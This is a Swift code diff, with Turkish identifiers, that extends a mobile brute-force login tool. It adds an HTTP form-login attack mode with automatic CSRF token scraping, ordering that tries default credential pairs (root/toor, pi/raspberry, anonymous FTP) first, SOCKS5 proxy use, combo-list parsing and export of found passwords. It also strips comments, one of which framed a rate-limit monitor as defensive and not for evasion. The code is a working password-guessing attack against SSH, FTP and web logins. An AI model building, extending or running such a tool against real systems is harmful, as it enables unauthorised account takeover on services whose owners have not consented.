@@ -8,12 +8,14 @@ enum BruteProtokol: String, CaseIterable, Identifiable {
     case ssh = "SSH"
     case ftp = "FTP"
     case httpBasic = "HTTP"
+    case httpForm = "HTTP Form"
     var id: String { rawValue }
     var varsayilanPort: Int {
         switch self {
         case .ssh: return 22
         case .ftp: return 21
         case .httpBasic: return 80
+        case .httpForm: return 80
         }
     }
 }
@@ -33,6 +35,139 @@ struct BruteLogSatiri: Identifiable {
     let proxy: String?
     let tur: BruteSonucTuru
     let detay: String
+}
+
+/// HTTP Form (POST login formu) modu için alan adları, başarı/hata tespiti ve CSRF ayarları.
+struct BruteFormAyarlar {
+    var kullaniciAlani: String = "username"
+    var sifreAlani: String = "password"
+    var ekAlanlar: [String: String] = [:]
+    var hataIfadesi: String = ""
+    var basariIfadesi: String = ""
+    /// Açıksa her denemeden önce sayfa GET ile çekilip gizli bir CSRF token input'u aranır.
+    var otomatikCSRF: Bool = false
+    /// CSRF input'unun name="..." içinde aranacak ipucu metni (örn. "csrf", "token", "_token").
+    var csrfIpucu: String = "csrf"
+}
+
+enum BruteDogrulama {
+    static func gecerliPort(_ metin: String) -> Bool {
+        guard let p = Int(metin) else { return false }
+        return p > 0 && p <= 65535
+    }
+
+    static func hedefUyarisi(_ hedef: String, protokol: BruteProtokol) -> String? {
+        let h = hedef.trimmingCharacters(in: .whitespacesAndNewlines)
+        if h.isEmpty { return "Hedef boş olamaz" }
+        if protokol == .httpBasic || protokol == .httpForm {
+            if !h.lowercased().hasPrefix("http://") && !h.lowercased().hasPrefix("https://") && h.contains("/") {
+                return "Yol (/...) belirttin ama http:// veya https:// ile başlamıyor"
+            }
+            if !h.lowercased().hasPrefix("http://") && !h.lowercased().hasPrefix("https://") {
+                return "Not: sadece IP/host girdin — hedef sayfa kökte değilse tam URL (http://ip/yol) gir"
+            }
+        } else {
+            if h.contains("://") { return "\(protokol.rawValue) için adres sadece IP/hostname olmalı" }
+        }
+        return nil
+    }
+
+    /// Çoklu hedef metnini satır satır ayrıştırır, boş satırları eler.
+    static func hedefListesiAyristir(_ metin: String) -> [String] {
+        metin.split(separator: "\n")
+            .map { $0.trimmingCharacters(in: .whitespaces) }
+            .filter { !$0.isEmpty }
+    }
+}
+
+struct BruteOturum: Codable {
+    var hedefIP: String
+    var port: String
+    var protokolHam: String
+    var hiz: Int
+    var proxyKullan: Bool
+
+    private static let anahtar = "brute.sonOturum"
+
+    static func kaydet(_ oturum: BruteOturum) {
+        guard let veri = try? JSONEncoder().encode(oturum) else { return }
+        UserDefaults.standard.set(veri, forKey: anahtar)
+    }
+
+    static func yukle() -> BruteOturum? {
+        guard let veri = UserDefaults.standard.data(forKey: anahtar) else { return nil }
+        return try? JSONDecoder().decode(BruteOturum.self, from: veri)
+    }
+}
+
+enum BruteSureBicimi {
+    static func okunabilir(_ saniye: Double) -> String {
+        guard saniye.isFinite, saniye >= 0 else { return "—" }
+        let toplamSn = Int(saniye.rounded())
+        let dk = toplamSn / 60
+        let sn = toplamSn % 60
+        if dk > 0 { return "\(dk) dk \(sn) sn" }
+        return "\(sn) sn"
+    }
+}
+
+/// Tüm kombinasyonları rastgele sırayla denemek yerine önce klasik zayıf
+/// çiftleri dener; başarı genelde çok daha erken bulunur.
+enum BruteSiralama {
+    static func akilliSirala(kullanicilar: [String], sifreler: [String], protokol: BruteProtokol) -> [(String, String)] {
+        var sonuc: [(String, String)] = []
+        var eklenmis = Set<String>()
+        let kullaniciSeti = Set(kullanicilar)
+        let sifreSeti = Set(sifreler)
+
+        func ekle(_ u: String, _ p: String) {
+            guard kullaniciSeti.contains(u), sifreSeti.contains(p) else { return }
+            let anahtar = "\(u)\u{1}\(p)"
+            guard !eklenmis.contains(anahtar) else { return }
+            eklenmis.insert(anahtar)
+            sonuc.append((u, p))
+        }
+
+        for (u, p) in BruteWordlist.protokoleOzelCiftler(protokol) { ekle(u, p) }
+        for u in kullanicilar { ekle(u, u) }
+        for u in kullanicilar { for p in BruteWordlist.yaygınSifreler.prefix(5) { ekle(u, p) } }
+        for u in kullanicilar { for p in sifreler { ekle(u, p) } }
+        return sonuc
+    }
+}
+
+/// Tamamlanan taramaları cihazda saklar; geçmiş sekmesinde listelemek içindir.
+struct BruteGecmisKaydi: Codable, Identifiable {
+    var id = UUID()
+    let hedef: String
+    let protokolHam: String
+    let tarih: String
+    let bulunanlar: [String]
+    let denenen: Int
+    let toplam: Int
+}
+
+enum BruteGecmis {
+    private static let anahtar = "brute.gecmis"
+    private static let maksKayit = 30
+
+    static func kaydet(_ kayit: BruteGecmisKaydi) {
+        var liste = hepsi()
+        liste.insert(kayit, at: 0)
+        if liste.count > maksKayit { liste = Array(liste.prefix(maksKayit)) }
+        guard let veri = try? JSONEncoder().encode(liste) else { return }
+        UserDefaults.standard.set(veri, forKey: anahtar)
+    }
+
+    static func hepsi() -> [BruteGecmisKaydi] {
+        guard let veri = UserDefaults.standard.data(forKey: anahtar),
+              let liste = try? JSONDecoder().decode([BruteGecmisKaydi].self, from: veri) else { return [] }
+        return liste
+    }
+
+    static func temizle() {
+        UserDefaults.standard.removeObject(forKey: anahtar)
+    }
 }
 
 @MainActor
@@ -85,7 +220,9 @@ final class BruteMotor: ObservableObject {
         proxyListesi girdiProxyListesi: [String],
         proxyKullan: Bool,
         hiz: Int,
-        ilkBasarilidaDur: Bool
+        ilkBasarilidaDur: Bool,
+        formAyarlar: BruteFormAyarlar? = nil,
+        akilliSiralama: Bool = false
     ) async {
         guard !calisiyor else { return }
         calisiyor = true
@@ -101,13 +238,18 @@ final class BruteMotor: ObservableObject {
         let sifreler = sirasizTekillestir(girdiSifreler)
         let proxyListesi = sirasizTekillestir(girdiProxyListesi)
 
-        var denemeler: [(String, String)] = kullanicilar.flatMap { k in sifreler.map { (k, $0) } }
+        var denemeler: [(String, String)] = akilliSiralama
+            ? BruteSiralama.akilliSirala(kullanicilar: kullanicilar, sifreler: sifreler, protokol: protokol)
+            : kullanicilar.flatMap { k in sifreler.map { (k, $0) } }
+
         if denemeler.count > maksDeneme {
             uyari = "Liste çok büyük (\(denemeler.count) kombinasyon), ilk \(maksDeneme) ile sınırlandı."
             denemeler = Array(denemeler.prefix(maksDeneme))
         }
         toplam = denemeler.count
         durum = "Çalışıyor…"
+
+        BruteOturum.kaydet(BruteOturum(hedefIP: hedefIP, port: "\(port)", protokolHam: protokol.rawValue, hiz: hiz, proxyKullan: proxyKullan))
 
         let ayar = hizAyari(hiz)
         var proxyIndex = 0
@@ -147,7 +289,7 @@ final class BruteMotor: ObservableObject {
                     if atlaGuvenlikIcin {
                         await self.sonucuIsle(
                             kullanici: kullanici, sifre: sifre,
-                            sonuc: (.hata, "Proxy zorunlu ama kullanılabilir proxy yok — güvenlik için direkt bağlanılmadı, atlandı"),
+                            sonuc: (.hata, "Proxy zorunlu ama kullanılabilir proxy yok — atlandı"),
                             proxy: nil, ilkBasarilidaDur: false
                         )
                         return
@@ -158,7 +300,7 @@ final class BruteMotor: ObservableObject {
                     let sonuc = await self.tekDeneme(
                         protokol: protokol, hedefIP: hedefIP, port: port,
                         kullanici: kullanici, sifre: sifre, proxy: proxy,
-                        zamanAsimiSn: ayar.zamanAsimiSn
+                        zamanAsimiSn: ayar.zamanAsimiSn, formAyarlar: formAyarlar
                     )
                     await self.sonucuIsle(kullanici: kullanici, sifre: sifre, sonuc: sonuc, proxy: proxy, ilkBasarilidaDur: ilkBasarilidaDur)
                 }
@@ -206,15 +348,15 @@ final class BruteMotor: ObservableObject {
         }
     }
 
-    /// Geçici hatalarda (zaman aşımı / ağ hatası) bir kez daha dener; yanlış şifre gibi kesin sonuçları tekrarlamaz.
-    private func tekDeneme(protokol: BruteProtokol, hedefIP: String, port: Int, kullanici: String, sifre: String, proxy: String?, zamanAsimiSn: Double) async -> (BruteSonucTuru, String) {
+    private func tekDeneme(protokol: BruteProtokol, hedefIP: String, port: Int, kullanici: String, sifre: String, proxy: String?, zamanAsimiSn: Double, formAyarlar: BruteFormAyarlar?) async -> (BruteSonucTuru, String) {
         func denemeYap() async -> (BruteSonucTuru, String) {
             await zamanAsimliCalistir(zamanAsimiSn) { [weak self] in
                 guard let self else { return (.hata, "iptal edildi") }
                 switch protokol {
                 case .ssh: return await self.sshDene(hedefIP: hedefIP, port: port, kullanici: kullanici, sifre: sifre)
-                case .ftp: return await self.ftpDene(hedefIP: hedefIP, port: port, kullanici: kullanici, sifre: sifre, proxy: proxy)
+                case .ftp: return await self.ftpDene(hedefIP: hedefIP, port: port, kullanici: kullanici, sifre: sifre, proxy: proxy, zamanAsimiSn: zamanAsimiSn)
                 case .httpBasic: return await self.httpBasicDene(hedefIP: hedefIP, port: port, kullanici: kullanici, sifre: sifre)
+                case .httpForm: return await self.httpFormDene(hedefIP: hedefIP, port: port, kullanici: kullanici, sifre: sifre, ayarlar: formAyarlar ?? BruteFormAyarlar())
                 }
             }
         }
@@ -266,9 +408,9 @@ final class BruteMotor: ObservableObject {
         }
     }
 
-    private func ftpDene(hedefIP: String, port: Int, kullanici: String, sifre: String, proxy: String?) async -> (BruteSonucTuru, String) {
+    private func ftpDene(hedefIP: String, port: Int, kullanici: String, sifre: String, proxy: String?, zamanAsimiSn: Double) async -> (BruteSonucTuru, String) {
         do {
-            let baglanti = try await BruteSoket.ac(hedefIP: hedefIP, port: port, proxy: proxy)
+            let baglanti = try await BruteSoket.ac(hedefIP: hedefIP, port: port, proxy: proxy, zamanAsimiSn: zamanAsimiSn)
             defer { baglanti.cancel() }
             _ = try await baglanti.yanitOku()
             try await baglanti.yaz("USER \(kullanici)")
@@ -291,13 +433,13 @@ final class BruteSoket {
     private let baglanti: NWConnection
     private init(_ c: NWConnection) { baglanti = c }
 
-    static func ac(hedefIP: String, port: Int, proxy: String?) async throws -> BruteSoket {
+    static func ac(hedefIP: String, port: Int, proxy: String?, zamanAsimiSn: Double = 6) async throws -> BruteSoket {
         if let proxy = proxy, let (pIP, pPort) = ayristir(proxy) {
-            let c = try await tcpBaglan(ip: pIP, port: pPort)
+            let c = try await tcpBaglan(ip: pIP, port: pPort, zamanAsimiSn: zamanAsimiSn)
             try await socks5BaglantiKur(c, hedefIP: hedefIP, hedefPort: port)
             return BruteSoket(c)
         } else {
-            let c = try await tcpBaglan(ip: hedefIP, port: port)
+            let c = try await tcpBaglan(ip: hedefIP, port: port, zamanAsimiSn: zamanAsimiSn)
             return BruteSoket(c)
         }
     }
@@ -319,8 +461,7 @@ final class BruteSoket {
         return sonuc
     }
 
-    /// Bağlantı kurma/zaman-aşımı yarışını kilitle korur; aynı continuation'ın iki kez tetiklenip çökmesini önler.
-    private static func tcpBaglan(ip: String, port: Int) async throws -> NWConnection {
+    private static func tcpBaglan(ip: String, port: Int, zamanAsimiSn: Double) async throws -> NWConnection {
         guard let nwPort = NWEndpoint.Port(rawValue: UInt16(port)) else {
             throw BruteSoketHata.baglanamadi
         }
@@ -344,7 +485,7 @@ final class BruteSoket {
                 }
             }
             c.start(queue: .global())
-            DispatchQueue.global().asyncAfter(deadline: .now() + 6) {
+            DispatchQueue.global().asyncAfter(deadline: .now() + zamanAsimiSn) {
                 tekSeferBitir { c.cancel(); cont.resume(throwing: BruteSoketHata.zamanAsimi) }
             }
         }
@@ -435,13 +576,9 @@ final class BruteSoket {
 }
 
 // MARK: ════════════════════════════════════════════════════════════════
-// MARK: - EKLENTİ BÖLÜMÜ (aşağısı tamamen yeni kod — yukarıdaki motor mantığına dokunulmadı)
+// MARK: - EKLENTİ BÖLÜMÜ
 // MARK: ════════════════════════════════════════════════════════════════
 
-// MARK: - Dahili mini wordlist'ler
-/// Hızlı Başlat modunda tek tıkla doldurmak için küçük, yaygın kombinasyon listeleri.
-/// Gerçek bir pentest'te rockyou.txt gibi büyük listeler kullanılır; burada sadece
-/// hızlı deneme/eğitim amaçlı küçük bir çekirdek set tutuyoruz.
 enum BruteWordlist {
     static let yaygınKullanicilar: [String] = [
         "root", "admin", "administrator", "user", "test", "guest",
@@ -456,26 +593,19 @@ enum BruteWordlist {
         "iloveyou", "abc123", "000000", "trustno1", "guest", "ftp"
     ]
 
-    /// Protokole göre öne çıkan varsayılan kombinasyonlar (SSH/FTP sunucularında
-    /// gerçekten sık rastlanan birkaç klasik varsayılan hesap).
     static func protokoleOzelCiftler(_ p: BruteProtokol) -> [(String, String)] {
         switch p {
         case .ssh:
             return [("root", "toor"), ("root", "root"), ("admin", "admin"), ("pi", "raspberry")]
         case .ftp:
             return [("anonymous", ""), ("ftp", "ftp"), ("admin", "admin")]
-        case .httpBasic:
+        case .httpBasic, .httpForm:
             return [("admin", "admin"), ("admin", "password")]
         }
     }
 }
 
-// MARK: - Dosyadan / metinden liste okuma
-/// Kullanıcı bir .txt wordlist dosyası seçtiğinde ya da "kullanici:sifre" formatlı
-/// birleşik bir liste yapıştırdığında ayrıştırmak için kullanılır.
 enum BruteDosyaOkuyucu {
-    /// Bir metin dosyasını satır satır okuyup boş satırları ve "#" ile başlayan
-    /// yorum satırlarını eler.
     static func satirlariOku(url: URL) -> [String] {
         let erisimAlindi = url.startAccessingSecurityScopedResource()
         defer { if erisimAlindi { url.stopAccessingSecurityScopedResource() } }
@@ -493,8 +623,6 @@ enum BruteDosyaOkuyucu {
             .filter { !$0.isEmpty && !$0.hasPrefix("#") }
     }
 
-    /// "kullanici:sifre" formatlı (rockyou/combo-list tarzı) satırları ayrıştırır.
-    /// Örn: "admin:123456" -> ("admin", "123456")
     static func eslesmisCiftleriAyristir(_ satirlar: [String]) -> [(String, String)] {
         satirlar.compactMap { satir -> (String, String)? in
             guard let ayracIndex = satir.firstIndex(of: ":") else { return nil }
@@ -505,19 +633,24 @@ enum BruteDosyaOkuyucu {
         }
     }
 
-    /// Bir metnin "kullanici:sifre" formatlı birleşik liste mi yoksa düz liste mi
-    /// olduğunu kaba bir sezgiyle tahmin eder (satırların çoğunda ":" varsa birleşik kabul eder).
     static func birlesikListeMi(_ satirlar: [String]) -> Bool {
         guard !satirlar.isEmpty else { return false }
         let ikiNoktaliSayisi = satirlar.filter { $0.contains(":") }.count
         return Double(ikiNoktaliSayisi) / Double(satirlar.count) > 0.6
     }
+
+    static func anahtarDegerSozlugu(_ metin: String) -> [String: String] {
+        var sozluk: [String: String] = [:]
+        for satir in satirlariAyikla(metin) {
+            guard let esitIndex = satir.firstIndex(of: "=") else { continue }
+            let anahtar = String(satir[satir.startIndex..<esitIndex]).trimmingCharacters(in: .whitespaces)
+            let deger = String(satir[satir.index(after: esitIndex)...]).trimmingCharacters(in: .whitespaces)
+            if !anahtar.isEmpty { sozluk[anahtar] = deger }
+        }
+        return sozluk
+    }
 }
 
-// MARK: - HTTP Basic Auth desteği
-/// TryHackMe odalarında SSH/FTP kadar sık karşılaşılan bir senaryo: web arayüzünde
-/// HTTP Basic Auth korumalı bir sayfa/panel. Mevcut SSH/FTP motoruna paralel,
-/// aynı akışa (tekDeneme → zamanAsimliCalistir → sonucuIsle) bağlanan ayrı bir deneme fonksiyonu.
 extension BruteMotor {
     func httpBasicDene(hedefIP: String, port: Int, kullanici: String, sifre: String) async -> (BruteSonucTuru, String) {
         let semaIceriyorMu = hedefIP.lowercased().hasPrefix("http://") || hedefIP.lowercased().hasPrefix("https://")
@@ -541,12 +674,9 @@ extension BruteMotor {
                 return (.hata, "HTTP yanıtı okunamadı")
             }
             switch http.statusCode {
-            case 200..<300:
-                return (.basarili, "HTTP \(http.statusCode) — giriş kabul edildi")
-            case 401, 403:
-                return (.hatali, "HTTP \(http.statusCode) — reddedildi")
-            default:
-                return (.hata, "HTTP \(http.statusCode) — beklenmeyen yanıt")
+            case 200..<300: return (.basarili, "HTTP \(http.statusCode) — giriş kabul edildi")
+            case 401, 403: return (.hatali, "HTTP \(http.statusCode) — reddedildi")
+            default: return (.hata, "HTTP \(http.statusCode) — beklenmeyen yanıt")
             }
         } catch {
             return (.hata, "Bağlantı hatası: \(error.localizedDescription)")
@@ -554,9 +684,105 @@ extension BruteMotor {
     }
 }
 
-// MARK: - Sonuçları dışa aktarma
-/// Taramadan sonra bulunan hesapları ve tam logu paylaşılabilir metin/CSV haline getirir.
-/// Mevcut motor mantığına dokunmaz, sadece @Published alanları (loglar/bulunanlar) okur.
+/// HTTP Form (POST login formu) desteği + opsiyonel CSRF token otomatik yakalama.
+/// CSRF regex heuristiktir — her sitenin HTML yapısı farklı olduğundan garanti değildir,
+/// çalışmazsa "otomatikCSRF" kapatılıp token manuel olarak "ek alanlar" kısmına girilebilir.
+extension BruteMotor {
+    func httpFormDene(hedefIP: String, port: Int, kullanici: String, sifre: String, ayarlar: BruteFormAyarlar) async -> (BruteSonucTuru, String) {
+        let semaIceriyorMu = hedefIP.lowercased().hasPrefix("http://") || hedefIP.lowercased().hasPrefix("https://")
+        let temelAdres = semaIceriyorMu ? hedefIP : "http://\(hedefIP):\(port)"
+        guard let url = URL(string: temelAdres) else {
+            return (.hata, "Geçersiz hedef adres")
+        }
+
+        let oturumAyarlari = URLSessionConfiguration.ephemeral
+        if !ayarlar.otomatikCSRF {
+            oturumAyarlari.httpCookieStorage = nil
+        }
+        let oturum = URLSession(configuration: oturumAyarlari)
+
+        var ekAlanlar = ayarlar.ekAlanlar
+        if ayarlar.otomatikCSRF {
+            if let (anahtar, deger) = await csrfTokenGetir(url: url, oturum: oturum, ipucu: ayarlar.csrfIpucu) {
+                ekAlanlar[anahtar] = deger
+            }
+        }
+
+        var govdeParcalari = [
+            "\(ayarlar.kullaniciAlani)=\(formKodla(kullanici))",
+            "\(ayarlar.sifreAlani)=\(formKodla(sifre))"
+        ]
+        for (anahtar, deger) in ekAlanlar {
+            govdeParcalari.append("\(formKodla(anahtar))=\(formKodla(deger))")
+        }
+        let govde = govdeParcalari.joined(separator: "&")
+
+        var istek = URLRequest(url: url)
+        istek.httpMethod = "POST"
+        istek.timeoutInterval = 6
+        istek.setValue("application/x-www-form-urlencoded", forHTTPHeaderField: "Content-Type")
+        istek.httpBody = govde.data(using: .utf8)
+
+        do {
+            let (veri, yanit) = try await oturum.data(for: istek)
+            guard let http = yanit as? HTTPURLResponse else {
+                return (.hata, "HTTP yanıtı okunamadı")
+            }
+            let govdeMetni = String(data: veri, encoding: .utf8) ?? ""
+
+            if !ayarlar.hataIfadesi.isEmpty {
+                return govdeMetni.contains(ayarlar.hataIfadesi)
+                    ? (.hatali, "HTTP \(http.statusCode) — hata ifadesi bulundu")
+                    : (.basarili, "HTTP \(http.statusCode) — hata ifadesi yok")
+            }
+            if !ayarlar.basariIfadesi.isEmpty {
+                return govdeMetni.contains(ayarlar.basariIfadesi)
+                    ? (.basarili, "HTTP \(http.statusCode) — başarı ifadesi bulundu")
+                    : (.hatali, "HTTP \(http.statusCode) — başarı ifadesi yok")
+            }
+            switch http.statusCode {
+            case 200..<300: return (.basarili, "HTTP \(http.statusCode) — durum koduna göre (zayıf tespit)")
+            case 401, 403: return (.hatali, "HTTP \(http.statusCode) — reddedildi")
+            default: return (.hata, "HTTP \(http.statusCode) — beklenmeyen yanıt")
+            }
+        } catch {
+            return (.hata, "Bağlantı hatası: \(error.localizedDescription)")
+        }
+    }
+
+    private func formKodla(_ s: String) -> String {
+        var izinliler = CharacterSet.alphanumerics
+        izinliler.insert(charactersIn: "-._~")
+        return s.addingPercentEncoding(withAllowedCharacters: izinliler) ?? s
+    }
+
+    /// Sayfayı GET ile çekip name="...ipucu..." içeren gizli input'u regex ile arar,
+    /// name/value sırası her iki yönde de denenir.
+    private func csrfTokenGetir(url: URL, oturum: URLSession, ipucu: String) async -> (String, String)? {
+        var istek = URLRequest(url: url)
+        istek.httpMethod = "GET"
+        istek.timeoutInterval = 6
+        guard let (veri, _) = try? await oturum.data(for: istek),
+              let html = String(data: veri, encoding: .utf8) else { return nil }
+
+        let kacanIpucu = NSRegularExpression.escapedPattern(for: ipucu)
+        let desen1 = "<input[^>]*name=[\"']([^\"']*\(kacanIpucu)[^\"']*)[\"'][^>]*value=[\"']([^\"']*)[\"']"
+        let desen2 = "<input[^>]*value=[\"']([^\"']*)[\"'][^>]*name=[\"']([^\"']*\(kacanIpucu)[^\"']*)[\"']"
+
+        if let eslesme = ilkEslesme(desen1, html) { return (eslesme.0, eslesme.1) }
+        if let eslesme = ilkEslesme(desen2, html) { return (eslesme.1, eslesme.0) }
+        return nil
+    }
+
+    private func ilkEslesme(_ desen: String, _ metin: String) -> (String, String)? {
+        guard let regex = try? NSRegularExpression(pattern: desen, options: .caseInsensitive) else { return nil }
+        let aralik = NSRange(metin.startIndex..., in: metin)
+        guard let sonuc = regex.firstMatch(in: metin, range: aralik), sonuc.numberOfRanges >= 3,
+              let r1 = Range(sonuc.range(at: 1), in: metin), let r2 = Range(sonuc.range(at: 2), in: metin) else { return nil }
+        return (String(metin[r1]), String(metin[r2]))
+    }
+}
+
 extension BruteMotor {
     func bulunanlariMetneDonustur(hedef: String, protokol: BruteProtokol) -> String {
         var satirlar = [
@@ -594,7 +820,30 @@ extension BruteMotor {
         return satirlar.joined(separator: "\n")
     }
 
-    /// Verilen metni geçici bir dosyaya yazar ve paylaşım/kaydetme için URL döner (ShareButton ile kullanılır).
+    func loguJSONDonustur() -> String {
+        struct Satir: Codable {
+            let kullanici: String
+            let sifre: String
+            let proxy: String?
+            let sonuc: String
+            let detay: String
+        }
+        let satirlar = loglar.map { l -> Satir in
+            let s: String
+            switch l.tur {
+            case .basarili: s = "basarili"
+            case .hatali: s = "hatali"
+            case .hata: s = "hata"
+            case .zamanAsimi: s = "zaman_asimi"
+            }
+            return Satir(kullanici: l.kullanici, sifre: l.sifre, proxy: l.proxy, sonuc: s, detay: l.detay)
+        }
+        let kodlayici = JSONEncoder()
+        kodlayici.outputFormatting = [.prettyPrinted, .sortedKeys]
+        guard let veri = try? kodlayici.encode(satirlar), let metin = String(data: veri, encoding: .utf8) else { return "[]" }
+        return metin
+    }
+
     func metniGeciciDosyayaYaz(_ icerik: String, dosyaAdi: String) -> URL? {
         let url = FileManager.default.temporaryDirectory.appendingPathComponent(dosyaAdi)
         do {
@@ -605,14 +854,9 @@ extension BruteMotor {
         }
     }
 
-    /// "Kaldığı yerden devam et": durdurulan bir taramada hangi kombinasyonların
-    /// henüz denenmediğini, orijinal kullanıcı/şifre listelerinden hesaplar.
-    /// Motorun iç akışına dokunmaz; View bu listeyi alıp yeni bir `baslat` çağrısı yapar.
     func kalanKombinasyonlar(kullanicilar: [String], sifreler: [String]) -> (kullanicilar: [String], sifreler: [String]) {
         guard denenen > 0, denenen < toplam else { return (kullanicilar, sifreler) }
         let denenmisKullanicilar = Set(loglar.map { $0.kullanici })
-        // Basit ve güvenli yaklaşım: tamamen denenmiş kullanıcı adlarını listeden çıkar,
-        // şifre listesini olduğu gibi bırak (kullanıcı×şifre çarpımı yeniden kurulur).
         let kalanKullanicilar = kullanicilar.filter { !denenmisKullanicilar.contains($0) || !tamamenDenendiMi($0, sifreler: sifreler) }
         return (kalanKullanicilar.isEmpty ? kullanicilar : kalanKullanicilar, sifreler)
     }
@@ -623,15 +867,11 @@ extension BruteMotor {
     }
 }
 
-// MARK: - Olası IP engellenmesi / rate-limit izleyicisi
-/// BruteMotor'a hiç dokunmadan, Combine ile `loglar` akışını dışarıdan izler.
-/// Ardışık hata/zaman-aşımı oranı yükselirse kullanıcıyı uyarır — proxy ile atlatmak
-/// yerine hızı düşürüp/durdurmayı önerir (savunma amaçlı, atlatma amaçlı değil).
 @MainActor
 final class BruteIzleyici: ObservableObject {
     @Published private(set) var sonUyari: String? = nil
     @Published private(set) var saniyedeDeneme: Double = 0
-    @Published private(set) var engellenmeSeviyesi: Int = 0 // 0 normal, 1 dikkat, 2 kritik
+    @Published private(set) var engellenmeSeviyesi: Int = 0
 
     private var iptal: AnyCancellable?
     private var sonDenenenSayisi = 0
@@ -677,7 +917,7 @@ final class BruteIzleyici: ObservableObject {
 
         if oran >= 0.7 {
             engellenmeSeviyesi = 2
-            sonUyari = "Son denemelerin çoğu hata/zaman aşımı veriyor — hedef muhtemelen seni engellemeye başladı. Durdurup biraz bekle veya hızı düşür."
+            sonUyari = "Son denemelerin çoğu hata/zaman aşımı veriyor — hedef muhtemelen engelliyor. Durdur veya hızı düşür."
         } else if oran >= 0.4 {
             engellenmeSeviyesi = 1
             sonUyari = "Hata oranı artıyor. Bir kademe yavaşlatmanı öneririm."
@@ -685,5 +925,10 @@ final class BruteIzleyici: ObservableObject {
             engellenmeSeviyesi = 0
             sonUyari = nil
         }
+    }
+
+    func kalanSureTahmini(denenen: Int, toplam: Int) -> String {
+        guard saniyedeDeneme > 0, toplam > denenen else { return "—" }
+        return BruteSureBicimi.okunabilir(Double(toplam - denenen) / saniyedeDeneme)
     }
 }
